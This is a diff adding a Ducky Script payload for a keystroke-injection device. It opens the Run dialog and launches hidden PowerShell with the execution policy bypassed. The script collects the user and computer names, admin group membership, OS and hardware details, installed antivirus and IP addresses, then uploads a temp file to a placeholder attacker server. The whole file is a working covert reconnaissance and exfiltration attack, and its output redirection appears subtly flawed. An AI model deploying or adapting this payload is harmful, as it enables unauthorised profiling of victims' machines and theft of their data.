@@ -1,0 +1,14 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\r.txt';'=== #IP# ===';'USER:
+STRING  '+$env:USERNAME+' | '+$env:COMPUTERNAME;whoami /groups | Select-String 'Admin';Get-CimInstance
+STRING  Win32_OperatingSystem|%{$_.Caption;$_.Version;$_.InstallDate};Get-CimInstance
+STRING  Win32_ComputerSystem|%{$_.Manufacturer+' '+$_.Model+' RAM
+STRING  '+[math]::Round($_.TotalPhysicalMemory/1GB,1)+'GB'};Get-CimInstance
+STRING  Win32_Processor|%{$_.Name};Get-PSDrive C|%{'DISK FREE
+STRING  '+[math]::Round($_.Free/1GB,1)+'GB'};Get-CimInstance -Namespace root/SecurityCenter2 -Class
+STRING  AntiVirusProduct|%{$_.displayName};ipconfig|Select-String 'IPv4'|Out-File $o -Encoding
+STRING  utf8;$w=New-Object Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$o)|Out-Null"
+ENTER
